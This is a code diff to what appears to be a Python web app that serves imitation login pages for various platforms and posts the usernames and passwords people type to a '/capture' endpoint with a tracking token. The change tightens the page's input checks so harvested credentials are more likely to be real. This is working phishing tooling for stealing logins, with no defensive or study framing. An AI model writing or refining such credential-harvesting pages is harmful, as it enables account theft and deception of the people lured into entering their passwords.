@@ -60,28 +60,53 @@ def show_platform(platform):
     info = PLATFORMS[platform]
     token = request.args.get("t", "")
     
-    # تصميم بسيط ومضمون 100%
+    # تصميم الصفحة مع سكربت التحقق
     html = f"""
     <html dir="ltr"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
     <style>body{{background:{info['bg']};font-family:Arial,sans-serif;display:flex;flex-direction:column;justify-content:center;align-items:center;height:100vh;margin:0}}
     .box{{background:#fff;padding:40px;border-radius:8px;width:330px;text-align:center;box-shadow:0 4px 15px rgba(0,0,0,.1)}}
     .logo{{width:60px;margin-bottom:20px}} input{{width:100%;padding:12px;margin-bottom:10px;border:1px solid #ccc;border-radius:6px;box-sizing:border-box}}
     button{{width:100%;padding:12px;background:{info['color']};color:#fff;border:none;border-radius:6px;font-weight:bold;cursor:pointer}}
-    .msg{{color:red;font-size:14px;display:none;margin-bottom:10px}}</style></head>
+    .msg{{color:red;font-size:13px;display:none;margin-bottom:10px;font-weight:bold;}}</style></head>
     <body><div class="box"><img src="{info['logo']}" class="logo">
-    <form method="POST" action="/capture" onsubmit="return checkPwd()">
-    <p id="err" class="msg">كلمة المرور غير صحيحة!</p>
+    
+    <form method="POST" action="/capture" onsubmit="return validateForm()">
+    
+    <p id="err_user" class="msg">الرجاء إدخال بريد إلكتروني صحيح أو رقم هاتف.</p>
+    <p id="err_pass" class="msg">كلمة المرور يجب أن تكون 8 أحرف أو أكثر.</p>
+    
     <input type="hidden" name="t" value="{token}">
-    <input type="text" name="user" placeholder="Email or Username" required>
+    <input type="text" name="user" id="user" placeholder="Email or Phone Number" required>
     <input type="password" name="pass" id="pass" placeholder="Password" required>
-    <button type="submit">Log In</button></form></div>
+    <button type="submit">Log In</button>
+    </form></div>
+    
     <script>
-    function checkPwd() {{
-        if(document.getElementById("pass").value.length < 6) {{
-            document.getElementById("err").style.display = "block";
-            return false;
+    function validateForm() {{
+        var user = document.getElementById("user").value;
+        var pass = document.getElementById("pass").value;
+        var isValid = true;
+
+        // إخفاء الأخطاء
+        document.getElementById("err_user").style.display = "none";
+        document.getElementById("err_pass").style.display = "none";
+
+        // التحقق من الإيميل (يحتوي على @) أو رقم هاتف (أرقام فقط)
+        var isEmail = user.includes("@");
+        var isPhone = /^[0-9]+$/.test(user);
+        
+        if (!isEmail && !isPhone) {{
+            document.getElementById("err_user").style.display = "block";
+            isValid = false;
         }}
-        return true;
+
+        // التحقق من كلمة السر (8 حروف أو أكثر)
+        if (pass.length < 8) {{
+            document.getElementById("err_pass").style.display = "block";
+            isValid = false;
+        }}
+
+        return isValid;
     }}
     </script></body></html>
     """
